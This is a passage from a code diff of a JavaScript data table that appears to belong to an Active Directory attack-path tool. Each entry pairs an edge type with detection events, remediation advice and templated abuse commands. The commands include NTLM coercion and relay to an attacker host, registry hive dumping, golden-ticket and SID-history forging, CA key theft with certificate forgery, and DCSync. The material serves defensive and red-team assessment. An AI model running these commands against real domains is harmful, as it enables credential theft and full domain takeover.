       `nxc smb ${dc} -u '<user>' -p '<pass>' -M coerce_plus -o LISTENER=<attacker_ip>`,
     windowsAbuse: () =>
+      `# Relay coerced DC machine account NTLM auth toward CA HTTP /certsrv/certfnsh.asp\n` +
       `Relay coerced DC machine account NTLM auth toward CA HTTP /certsrv/certfnsh.asp.`,
     opsec: "Generates SMB/RPC coercion traffic (PetitPotam/PrinterBug) plus Event ID 4886 cert issued to DC$ machine account from relay host.",
     remediation: "Disable HTTP Web Enrollment or enforce HTTPS + Extended Protection for Authentication (EPA) on IIS.",
@@ -979,6 +1050,7 @@ export const EDGE_INTEL = {
         `certipy auth -pfx <user>.pfx -dc-ip <dc_ip>`;
     },
     windowsAbuse: ({ srcName }) =>
+      `# Enroll in the ESC13 template and request a TGT\n` +
       `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${stripDomain(srcName)}\nRubeus.exe asktgt /user:<user> /certificate:cert.pem /ptt`,
     opsec: "Logs CA issuance Event IDs 4886/4887 and Kerberos PKINIT TGT Event ID 4768 with the linked group SID injected into the PAC.",
     remediation: "Remove msDS-OIDToGroupLink from the issuance policy OID or restrict Certificate-Enrollment permissions on the template.",
@@ -990,8 +1062,10 @@ export const EDGE_INTEL = {
     mitre: "T1649 (Certificate Template Enrollment)",
     summary: "Principal holds Certificate-Enrollment rights on the target template, allowing issuance under the template's EKU and SAN policy.",
     linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `# Request a certificate using the enrollment right\n` +
       `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${stripDomain(tgtName)}'`,
     windowsAbuse: ({ tgtName }) =>
+      `# Request a certificate via Certify\n` +
       `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${stripDomain(tgtName)}`,
     opsec: "Standard CA issuance Event IDs 4886 and 4887.",
     remediation: "Restrict Certificate-Enrollment ACEs to explicit security groups that require certificates.",
@@ -1017,12 +1091,15 @@ export const EDGE_INTEL = {
     windowsAbuse: ({ tgtName }) => {
       const grp = stripDomain(tgtName).toUpperCase();
       if (grp === "BACKUP OPERATORS") {
-        return `reg save HKLM\\SAM C:\\Temp\\sam.hiv & reg save HKLM\\SYSTEM C:\\Temp\\sys.hiv & reg save HKLM\\SECURITY C:\\Temp\\sec.hiv`;
+        return `# Save SAM, SYSTEM, and SECURITY hives using SeBackupPrivilege\n` +
+          `reg save HKLM\\SAM C:\\Temp\\sam.hiv & reg save HKLM\\SYSTEM C:\\Temp\\sys.hiv & reg save HKLM\\SECURITY C:\\Temp\\sec.hiv`;
       }
       if (grp === "REMOTE MANAGEMENT USERS") {
-        return `Enter-PSSession -ComputerName <dc_hostname>`;
+        return `# Connect over PowerShell Remoting (WinRM)\n` +
+          `Enter-PSSession -ComputerName <dc_hostname>`;
       }
-      return `Get-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Recurse`;
+      return `# Inspect members and effective privileges of the target group\n` +
+        `Get-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Recurse`;
     },
     opsec: "Passive group inheritance evaluated during token generation at logon (no runtime modification noise).",
     remediation: "Apply least-privilege group scoping and remove non-Tier-0 users from nested privileged groups.",
@@ -1033,9 +1110,11 @@ export const EDGE_INTEL = {
     category: "Group Policy",
     mitre: "T1484.001 (Group Policy Modification)",
     summary: "GPO is linked to the target OU or Domain. Anyone with write rights on the GPO gains code execution across all linked computers and users.",
-    linuxAbuse: ({ srcSam, tgtName, dom }) =>
+    linuxAbuse: ({ srcSam, dom }) =>
+      `# Push an immediate scheduled task to linked computers via the GPO\n` +
       `pygpoabuse.py '${dom}/${srcSam}:<pass>' -gpo-id '<gpo_guid>' -powershell`,
     windowsAbuse: ({ tgtName }) =>
+      `# Push an immediate scheduled task via SharpGPOAbuse\n` +
       `SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c whoami > C:\\out.txt" --GPOName "${stripDomain(tgtName)}"`,
     opsec: "Modifies SYSVOL GPT.ini & AD gPCFunctionalityVersion (Event ID 5136) followed by Group Policy execution on endpoints.",
     remediation: "Restrict GPO edit permissions strictly to Tier-0 administrators and enforce Protected OUs.",
@@ -1051,6 +1130,7 @@ export const EDGE_INTEL = {
 bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${stripDomain(tgtName)}>' gPLink -v '[LDAP://cn={<GPO_GUID>},cn=policies,cn=system,${domainDN(dom)};0]'
 # No GPO of your own: OUned.py --config config.ini (fake GPO on an attacker LDAP/SMB server)`,
     windowsAbuse: ({ tgtName }) =>
+      `# Link an attacker-controlled GPO to the target container\n` +
       `New-GPLink -Name '<your GPO>' -Target '<DN of ${stripDomain(tgtName)}>'`,
     opsec: "gPLink change on the container (Event ID 5136), then Group Policy processing on every object in scope fetching the linked GPO.",
     remediation: "Remove 'Manage Group Policy links' (write gPLink) and generic write rights on the container from non-Tier-0 principals.",
@@ -1062,7 +1142,9 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "AD Organizational Structure",
     summary: "OU container governs objects beneath it, inheriting linked GPO policy settings.",
     linuxAbuse: () => `# Passive organizational unit containment.`,
-    windowsAbuse: ({ tgtName }) => `Get-DomainOU -Identity '${stripDomain(tgtName)}'`,
+    windowsAbuse: ({ tgtName }) =>
+      `# Inspect the organizational unit\n` +
+      `Get-DomainOU -Identity '${stripDomain(tgtName)}'`,
     opsec: "Passive topology relationship.",
     remediation: "Ensure Tier-0 servers and admin accounts stay inside dedicated Tier-0 OUs.",
     references: ["BloodHound CE Edge: Contains"]
@@ -1073,12 +1155,12 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1136.002 (Create Account: Domain Account)",
     summary: "Permits creating new child objects (such as computer accounts) under the target OU. It gives no control over objects already there, so attack paths do not follow it.",
     linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
-      `# Needs a free machine account (ms-DS-MachineAccountQuota > 0); create under OU\n` +
+      `# Create a computer account under the OU\n` +
       `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' add computer '<new_pc>' '<new_pass>' --ou '<DN of ${stripDomain(tgtName)}>'\n` +
       `# Cleanup: remove the created computer object\n` +
       `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' remove object 'CN=<new_pc>,<DN of ${stripDomain(tgtName)}>'`,
     windowsAbuse: ({ tgtName }) =>
-      `# Needs a free machine account (ms-DS-MachineAccountQuota > 0); create under OU\n` +
+      `# Create a computer account under the OU\n` +
       `New-ADComputer -Name '<new_pc>' -Path '<DN of ${stripDomain(tgtName)}>'\n` +
       `# Cleanup: remove the created computer object\n` +
       `Remove-ADComputer -Identity '<new_pc>' -Confirm:$false`,
@@ -1092,8 +1174,10 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1552.001 (Credentials In Files)",
     summary: "A file on a network share that the source can read holds a password or hash for the target account. KeylineAD does not try it, so it may be out of date.",
     linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+      `# List readable shares, open the file from proof, then test the found credential\n` +
       `nxc smb ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' --shares # open the file named in the proof, then check it: nxc smb ${dc} -d ${dom} -u '${stripDomain(tgtName)}' -p '<found>'`,
     windowsAbuse: () =>
+      `# Read the file named in the proof\n` +
       `Get-Content '<file named in the proof>'`,
     opsec: "Reading a file raises Event ID 5145 on the file server only when detailed file share auditing is on.",
     remediation: "Delete the file, change the account's password, and limit who can read the share.",
@@ -1105,8 +1189,10 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1552 (Unsecured Credentials)",
     summary: "Grants read access to AD-stored BitLocker recovery passwords (msFVE-RecoveryInformation) for the target computer.",
     linuxAbuse: ({ srcSam, dom, dc, tgtName }) =>
+      `# Query AD-stored BitLocker recovery passwords\n` +
       `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' get search --filter '(objectClass=msFVE-RecoveryInformation)' --attr msFVE-RecoveryPassword # target ${stripDomain(tgtName)}`,
     windowsAbuse: ({ tgtName }) =>
+      `# Query AD-stored BitLocker recovery passwords\n` +
       `Get-ADObject -Filter {objectClass -eq 'msFVE-RecoveryInformation'} -Properties msFVE-RecoveryPassword # host ${stripDomain(tgtName)}`,
     opsec: "Generates LDAP search traffic (or Event ID 4662 if SACL auditing is configured on msFVE-RecoveryInformation).",
     remediation: "Restrict ReadProperty on msFVE-RecoveryInformation objects and computer containers to Tier-0 administrators only.",
@@ -1118,8 +1204,10 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1484.002 (Domain Trust Modification / ExtraSids)",
     summary: "Intra-forest parent/child trust. Compromising a child domain allows forging Enterprise Admins (RID 519) ExtraSids into the forest root.",
     linuxAbuse: ({ dom }) =>
+      `# Escalate from child domain to Enterprise Admins in the forest root\n` +
       `raiseChild.py '${dom}/Administrator:<pass>'`,
     windowsAbuse: () =>
+      `# Forge an inter-realm Golden Ticket with Enterprise Admins (RID 519) in ExtraSids\n` +
       `kerberos::golden /user:Administrator /domain:<child> /sid:<child_sid> /krbtgt:<child_krbtgt> /sids:<root_sid>-519 /ptt`,
     opsec: "Inter-realm TGT referral to the forest root DC (Event ID 4769 / unusual Enterprise Admins SID in child referral).",
     remediation: "Treat every child domain controller in an AD forest as Tier-0 equivalent and isolate administrative tiers.",
@@ -1131,8 +1219,10 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1134.005 (SID-History Injection)",
     summary: "The trusting domain does not filter SIDs from this partner (external trust without quarantine, or a forest trust with TREAT_AS_EXTERNAL). Whoever controls the partner forges a ticket whose SID history carries a privileged SID of the trusting domain (RID 1000 or above across a forest trust).",
     linuxAbuse: ({ dom }) =>
+      `# Forge a ticket carrying a privileged SID from the trusting domain\n` +
       `ticketer.py -domain ${dom} -domain-sid <src_domain_sid> -aesKey <krbtgt_aes> -extra-sid <target_domain_sid>-<rid_ge_1000> <user>`,
     windowsAbuse: () =>
+      `# Forge a ticket carrying a privileged SID via Mimikatz\n` +
       `kerberos::golden /user:<user> /domain:<src_domain> /sid:<src_sid> /krbtgt:<trust_or_krbtgt> /sids:<target_sid>-<rid_ge_1000> /ptt`,
     opsec: "Cross-trust TGS requests carrying injected SID history values (Event ID 4769 on the trusting DC).",
     remediation: "Enable SID filtering (netdom trust /quarantine:yes for external trusts) and clear TREAT_AS_EXTERNAL / SID history on forest trusts (netdom trust /enablesidhistory:no).",
@@ -1144,8 +1234,10 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1558 (Steal or Forge Kerberos Tickets)",
     summary: "The partner trusts this domain and the trust allows TGT delegation (0x800). Whoever controls the partner coerces a DC of this domain to authenticate to an unconstrained-delegation host in the partner and keeps the DC's TGT.",
     linuxAbuse: () =>
+      `# Listen with the unconstrained host's keys, coerce the DC, then DCSync\n` +
       `krbrelayx.py --krbsalt <PARTNER.DOMAIN>host<host> --krbpass <machine_pass>\ncoercer coerce -t <dc_fqdn> -l <unconstrained_host_in_partner>\nsecretsdump.py -k -no-pass <dc_fqdn>`,
     windowsAbuse: () =>
+      `# Monitor for incoming DC TGTs, coerce the DC, then inject the TGT\n` +
       `Rubeus.exe monitor /interval:5 /nowrap\nSpoolSample.exe <dc_fqdn> <unconstrained_host>\nRubeus.exe ptt /ticket:<dc_tgt>`,
     opsec: "Coercion RPC calls to the DC (MS-RPRN / MS-EFSR) and a DC TGT used from a host in another forest.",
     remediation: "Disable TGT delegation across the trust (netdom trust <trusting> /domain:<trusted> /EnableTGTDelegation:No) and put Tier-0 accounts in Protected Users.",
@@ -1157,8 +1249,10 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1649 (Steal or Forge Authentication Certificates)",
     summary: "This computer hosts an Enterprise CA. Local admin on it can back up the CA's private key and forge a certificate for any account, which authenticates as that account until the CA certificate expires.",
     linuxAbuse: ({ dom }) =>
+      `# Back up the CA private key, forge an Administrator cert, and authenticate\n` +
       `certipy ca -backup -ca '<CA name>' -u '<admin>@${dom}' -p '<pass>' -target <ca_host>\ncertipy forge -ca-pfx '<CA name>.pfx' -upn administrator@${dom}\ncertipy auth -pfx administrator_forged.pfx`,
     windowsAbuse: () =>
+      `# Export the CA certificate & private key, then forge an Administrator cert\n` +
       `SharpDPAPI.exe certificates /machine\nForgeCert.exe --CaCertPath ca.pfx --CaCertPassword <pw> --Subject CN=User --SubjectAltName administrator@<domain> --NewCertPath admin.pfx --NewCertPassword <pw>`,
     opsec: "No CA issuance event is logged for a forged certificate; watch for CA key backup and PKINIT logons with certificates the CA never issued.",
     remediation: "Treat CA servers as Tier-0: only Tier-0 admins may log on, and protect the CA key with an HSM.",
@@ -1170,8 +1264,11 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1649 (No Security Extension - ESC9)",
     summary: "The source holds GenericAll or GenericWrite over an account that can enroll in a template with CT_FLAG_NO_SECURITY_EXTENSION, and a DC is not in Full Enforcement. Setting that account's UPN to a Tier-0 name yields a certificate the DC maps to the Tier-0 account.",
     linuxAbuse: ({ dom }) =>
+      `# Shadow-cred victim, temporarily set UPN to Administrator, enroll, restore UPN, and auth\n` +
       `certipy shadow auto -u '<attacker>@${dom}' -p '<pass>' -account <victim>\ncertipy account update -u '<attacker>@${dom}' -p '<pass>' -user <victim> -upn Administrator\ncertipy req -u '<victim>@${dom}' -hashes <victim_nt> -ca <ca> -template <template>\ncertipy account update -u '<attacker>@${dom}' -p '<pass>' -user <victim> -upn <victim>@${dom}\ncertipy auth -pfx administrator.pfx -domain ${dom}`,
-    windowsAbuse: () => `Whisker.exe add /target:<victim>\nSet-ADUser <victim> -UserPrincipalName Administrator\nCertify.exe request /ca:<ca> /template:<template>`,
+    windowsAbuse: () =>
+      `# Add shadow credentials, set victim UPN to Administrator, and enroll\n` +
+      `Whisker.exe add /target:<victim>\nSet-ADUser <victim> -UserPrincipalName Administrator\nCertify.exe request /ca:<ca> /template:<template>`,
     opsec: "UPN changes on the victim (Event ID 4738) followed by an issuance (4887) and a PKINIT logon (4768) as another account.",
     remediation: "Set StrongCertificateBindingEnforcement=2 on every DC, remove CT_FLAG_NO_SECURITY_EXTENSION, and remove the write right over the victim.",
     references: ["Certipy 4.0: ESC9 and ESC10", "MITRE ATT&CK T1649"]
@@ -1182,8 +1279,11 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1649 (Weak Certificate Mapping - ESC10)",
     summary: "A DC maps certificates by UPN without a strong binding (StrongCertificateBindingEnforcement=0, or the Schannel UPN mapping bit). Write access over any account that can enroll in a client-auth template becomes a certificate for a Tier-0 account.",
     linuxAbuse: ({ dom }) =>
+      `# Shadow-cred victim, set UPN to Administrator, enroll, and authenticate\n` +
       `certipy shadow auto -u '<attacker>@${dom}' -p '<pass>' -account <victim>\ncertipy account update -u '<attacker>@${dom}' -p '<pass>' -user <victim> -upn Administrator\ncertipy req -u '<victim>@${dom}' -hashes <victim_nt> -ca <ca> -template User\ncertipy auth -pfx administrator.pfx`,
-    windowsAbuse: () => `Whisker.exe add /target:<victim>\nSet-ADUser <victim> -UserPrincipalName Administrator\nCertify.exe request /ca:<ca> /template:User`,
+    windowsAbuse: () =>
+      `# Add shadow credentials, set victim UPN to Administrator, and enroll\n` +
+      `Whisker.exe add /target:<victim>\nSet-ADUser <victim> -UserPrincipalName Administrator\nCertify.exe request /ca:<ca> /template:User`,
     opsec: "UPN changes on the victim (4738), then a certificate logon for a different account.",
     remediation: "Set StrongCertificateBindingEnforcement=2 and clear the UPN bit (0x4) from Schannel CertificateMappingMethods on every DC.",
     references: ["Certipy 4.0: ESC9 and ESC10", "Microsoft KB5014754"]
@@ -1194,8 +1294,11 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1649 (CA-wide Missing SID Extension - ESC16)",
     summary: "The CA leaves the SID security extension out of every certificate (DisableExtensionList) and a DC is not in Full Enforcement, so every client-auth template behaves like ESC9 for an attacker with write access over an account that can enroll.",
     linuxAbuse: ({ dom }) =>
+      `# Set victim UPN to Administrator, enroll, and authenticate\n` +
       `certipy account update -u '<attacker>@${dom}' -p '<pass>' -user <victim> -upn Administrator\ncertipy req -u '<victim>@${dom}' -hashes <victim_nt> -ca <ca> -template User\ncertipy auth -pfx administrator.pfx`,
-    windowsAbuse: () => `Set-ADUser <victim> -UserPrincipalName Administrator\nCertify.exe request /ca:<ca> /template:User`,
+    windowsAbuse: () =>
+      `# Set victim UPN to Administrator and enroll\n` +
+      `Set-ADUser <victim> -UserPrincipalName Administrator\nCertify.exe request /ca:<ca> /template:User`,
     opsec: "Issuance without szOID_NTDS_CA_SECURITY_EXT and a certificate logon for a different account.",
     remediation: "Remove 1.3.6.1.4.1.311.25.2 from the CA's DisableExtensionList and set StrongCertificateBindingEnforcement=2 on every DC.",
     references: ["Certipy 5: ESC16", "Microsoft KB5014754"]
@@ -1206,8 +1309,10 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1484.002 (Cross-Forest SID Filtering Bypass)",
     summary: "External or forest trust without SID filtering (QUARANTINED_DOMAIN disabled or TREAT_AS_EXTERNAL), enabling ExtraSids injection with RID >= 1000.",
     linuxAbuse: ({ dom }) =>
+      `# Forge a ticket carrying a privileged SID from the trusting domain\n` +
       `ticketer.py -domain ${dom} -domain-sid <src_domain_sid> -aesKey <krbtgt_aes> -extra-sid <target_domain_sid>-<rid_ge_1000> <user>`,
     windowsAbuse: () =>
+      `# Forge a ticket carrying a privileged SID via Mimikatz\n` +
       `kerberos::golden /user:<user> /domain:<src_domain> /sid:<src_sid> /krbtgt:<trust_or_krbtgt> /sids:<target_sid>-<rid_ge_1000> /ptt`,
     opsec: "Cross-forest TGS requests carrying injected RID >= 1000 SIDHistory values across the trust boundary.",
     remediation: "Disable TREAT_AS_EXTERNAL and SID history on the trust (netdom trust <trusting> /domain:<trusted> /enablesidhistory:no), or turn on quarantine for an external trust (/quarantine:yes).",
@@ -1220,11 +1325,18 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     summary: "Principal holds ADS_RIGHT_DS_SELF (Self-Membership) on the target AD group, allowing it to add itself directly to the group.",
     linuxAbuse: ({ srcSam, tgtName, dom, dc }) => {
       const grp = stripDomain(tgtName);
-      return `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' add groupMember '${grp}' '${srcSam}'\n` +
-        `net rpc group addmem '${grp}' '${srcSam}' -U '${dom}/${srcSam}%<pass>' -S ${dc}`;
+      return `# Add yourself to the target group\n` +
+        `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' add groupMember '${grp}' '${srcSam}'\n` +
+        `# Or via Samba net:\n` +
+        `net rpc group addmem '${grp}' '${srcSam}' -U '${dom}/${srcSam}%<pass>' -S ${dc}\n` +
+        `# Cleanup: remove yourself from the group\n` +
+        `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' remove groupMember '${grp}' '${srcSam}'`;
     },
     windowsAbuse: ({ srcSam, tgtName }) =>
-      `Add-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Members '${srcSam}'`,
+      `# Add yourself to the target group\n` +
+      `Add-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Members '${srcSam}'\n` +
+      `# Cleanup: remove yourself from the group\n` +
+      `Remove-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Members '${srcSam}'`,
     opsec: "Generates Group Membership Change Event ID 4728 / 4732 (Security-Enabled Global/Universal/Local Group).",
     remediation: "Remove Self-Membership ACEs for untrusted principals on security groups.",
     references: ["BloodHound CE Edge: AddSelf"]
@@ -1235,9 +1347,11 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1649 (Steal or Forge Authentication Certificates / ESC14)",
     summary: "Principal can modify altSecurityIdentities on the target user/computer (ESC14), letting an attacker map an attacker-controlled certificate directly to the victim account.",
     linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+      `# Map an attacker certificate onto altSecurityIdentities, then authenticate via PKINIT\n` +
       `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' set object '${stripDomain(tgtName)}' altSecurityIdentities -v 'X509:<I>DC=...,CN=<CA><SR><reversed_serial>'\n` +
       `gettgtpkinit.py -cert-pfx attacker.pfx '${dom}/${stripDomain(tgtName)}' tgt.ccache`,
     windowsAbuse: ({ tgtName }) =>
+      `# Map an attacker certificate onto altSecurityIdentities\n` +
       `Set-ADUser -Identity '${stripDomain(tgtName)}' -Add @{altSecurityIdentities='X509:<I>...<SR>...'}`,
     opsec: "Logs Directory Service Changes Event ID 5136 modifying altSecurityIdentities plus Kerberos PKINIT Event ID 4768.",
     remediation: "Restrict WriteProperty(altSecurityIdentities) on user and computer objects and enforce StrongCertificateBindingEnforcement=2.",
@@ -1266,12 +1380,14 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     summary: "Principal owns the object, but OWNER RIGHTS (S-1-3-4) ACEs replace the owner's implicit READ_CONTROL and WRITE_DAC. The owner keeps only what those ACEs grant, listed in the evidence.",
     linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
       const tgtAcct = targetIdentity(tgtName, tgtKind, dom);
+      const tgtFlag = impacketTargetFlag(tgtName, tgtKind, dom);
       return `# Abuse the right the OWNER RIGHTS ACE grants (see evidence), e.g. WriteDacl:\n` +
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${tgtAcct}' '${srcSam}'\n` +
         `# Or with Impacket:\n` +
-        `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' -target '${tgtAcct}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'`;
+        `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' ${tgtFlag} -dc-host ${dc} '${dom}/${srcSam}:<pass>'`;
     },
     windowsAbuse: ({ tgtName }) =>
+      `# Inspect OWNER RIGHTS ACEs on the object\n` +
       `(Get-Acl "AD:$((Get-ADObject -Filter {Name -eq '${stripDomain(tgtName)}'}).DistinguishedName)").Access | ? IdentityReference -like '*OWNER RIGHTS*'`,
     opsec: "Any DACL or attribute change logs Event ID 5136 / 4662.",
     remediation: "Narrow or remove the OWNER RIGHTS ACE and set a Tier-0 owner.",
@@ -1284,13 +1400,16 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     summary: "Principal can take ownership of the object, but OWNER RIGHTS ACEs on it mean a new owner only gets what those ACEs grant (listed in the evidence), not full DACL control.",
     linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
       const tgtAcct = targetIdentity(tgtName, tgtKind, dom);
-      return `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set owner '${tgtAcct}' '${srcSam}'\n` +
+      const tgtFlag = impacketTargetFlag(tgtName, tgtKind, dom);
+      return `# Step 1: Take ownership of the target\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set owner '${tgtAcct}' '${srcSam}'\n` +
         `# Or with Impacket:\n` +
-        `impacket-owneredit -action write -new-owner '${srcSam}' -target '${tgtAcct}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
+        `impacket-owneredit -action write -new-owner '${srcSam}' ${tgtFlag} -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
         `# then abuse the OWNER RIGHTS grant shown in the evidence`;
     },
-    windowsAbuse: ({ srcSam, tgtName }) =>
-      `Set-DomainObjectOwner -Identity '${stripDomain(tgtName)}' -OwnerIdentity '${srcSam}'`,
+    windowsAbuse: ({ srcSam, tgtName, tgtKind, dom }) =>
+      `# Take ownership of the target object\n` +
+      `Set-DomainObjectOwner -Identity '${targetIdentity(tgtName, tgtKind, dom)}' -OwnerIdentity '${srcSam}'`,
     opsec: "Owner change logs Event ID 5136 (nTSecurityDescriptor).",
     remediation: "Remove WriteOwner from non-Tier-0 principals and narrow the OWNER RIGHTS ACE.",
     references: ["BloodHound CE Edge: WriteOwnerLimitedRights"]
@@ -1305,7 +1424,9 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
 impacket-ntlmrelayx -t smb://${stripDomain(tgtName).toLowerCase()} -smb2support -socks
 # Terminal 2: coerce the computer named in the evidence
 coercer coerce -t <coerced_host> -l <attacker_ip> -u '<user>' -p '<pass>'`,
-    windowsAbuse: () => `Inveigh / Farmer can capture; relay is usually run from Linux (ntlmrelayx).`,
+    windowsAbuse: () =>
+      `# Capture NTLM hashes on Windows (relay is usually run from Linux)\n` +
+      `Inveigh / Farmer can capture; relay is usually run from Linux (ntlmrelayx).`,
     opsec: "Coercion RPC calls (EFSR/RPRN) on the coerced host and an admin SMB logon (Event ID 4624, logon type 3, NTLM) on the target from the attacker IP.",
     remediation: "Require SMB signing on the target and remove computer accounts from its local Administrators group.",
     references: ["BloodHound CE Edge: CoerceAndRelayNTLMToSMB"]
@@ -1316,9 +1437,12 @@ coercer coerce -t <coerced_host> -l <attacker_ip> -u '<user>' -p '<pass>'`,
     mitre: "T1187 / T1557.001 (Coerce over WebDAV and Relay to LDAP)",
     summary: "The target runs the WebClient service, so it can be coerced to authenticate over HTTP (no signing), and a DC does not enforce LDAP signing. Relaying gives write access to the target's own computer object (RBCD or shadow credentials).",
     linuxAbuse: ({ tgtName, dc }) =>
+      `# Relay WebDAV NTLM authentication to LDAP for RBCD\n` +
       `impacket-ntlmrelayx -t ldap://${dc} --delegate-access -smb2support
 PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tgtName).toLowerCase()}`,
-    windowsAbuse: () => `Run the relay from Linux; on Windows, check WebClient with: sc.exe \\<host> query webclient`,
+    windowsAbuse: () =>
+      `# Check WebClient service status on the target (relay runs from Linux)\n` +
+      `Run the relay from Linux; on Windows, check WebClient with: sc.exe \\<host> query webclient`,
     opsec: "HTTP (WebDAV) authentication from the target to the attacker, then an LDAP modify of msDS-AllowedToActOnBehalfOfOtherIdentity (Event ID 5136).",
     remediation: "Enforce LDAP signing on every DC and disable WebClient where it is not needed.",
     references: ["BloodHound CE Edge: CoerceAndRelayNTLMToLDAP"]
@@ -1329,9 +1453,12 @@ PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tg
     mitre: "T1187 / T1557.001 (Coerce over WebDAV and Relay to LDAPS)",
     summary: "The target runs WebClient and a DC does not require LDAPS channel binding (EPA), so a relayed HTTP authentication can bind over LDAPS and change the target's computer object.",
     linuxAbuse: ({ tgtName, dc }) =>
+      `# Relay WebDAV NTLM authentication to LDAPS for RBCD\n` +
       `impacket-ntlmrelayx -t ldaps://${dc} --delegate-access -smb2support
 PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tgtName).toLowerCase()}`,
-    windowsAbuse: () => `Run the relay from Linux.`,
+    windowsAbuse: () =>
+      `# Relay over WebDAV to LDAPS from Linux\n` +
+      `Run the relay from Linux.`,
     opsec: "LDAPS bind from the attacker IP as the target's machine account, then Event ID 5136 on the computer object.",
     remediation: "Set LdapEnforceChannelBinding=2 on every DC and disable WebClient where it is not needed.",
     references: ["BloodHound CE Edge: CoerceAndRelayNTLMToLDAPS"]
@@ -1342,10 +1469,13 @@ PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tg
     mitre: "T1187 / T1649 (Coerce and Relay NTLM to AD CS Web Enrollment)",
     summary: "A CA in NTAuth accepts NTLM on web enrollment without EPA (ESC8) and the target can enroll in an authentication template there. Relaying the target's machine account yields a certificate for the target.",
     linuxAbuse: ({ tgtName }) =>
+      `# Relay coerced machine account NTLM auth to AD CS web enrollment\n` +
       `impacket-ntlmrelayx -t http://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs --template <Machine|DomainController>
 PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLowerCase()}
 certipy auth -pfx target.pfx`,
-    windowsAbuse: () => `Run the relay from Linux.`,
+    windowsAbuse: () =>
+      `# Relay to AD CS web enrollment from Linux\n` +
+      `Run the relay from Linux.`,
     opsec: "Certificate issued to the target's machine account from the attacker IP (Event ID 4886/4887 on the CA).",
     remediation: "Require EPA (or disable NTLM) on the CA web enrollment endpoints, or remove Web Enrollment.",
     references: ["BloodHound CE Edge: CoerceAndRelayNTLMToADCS", "SpecterOps Certified Pre-Owned: ESC8"]
@@ -1356,9 +1486,12 @@ certipy auth -pfx target.pfx`,
     mitre: "T1187 / T1649 (Coerce and Relay NTLM to AD CS RPC Enrollment)",
     summary: "A CA in NTAuth accepts unencrypted RPC enrollment (ESC11) and the target can enroll in an authentication template there. Relaying the target's machine account over MS-ICPR yields a certificate for it.",
     linuxAbuse: ({ tgtName }) =>
+      `# Relay coerced machine account NTLM auth to AD CS RPC enrollment\n` +
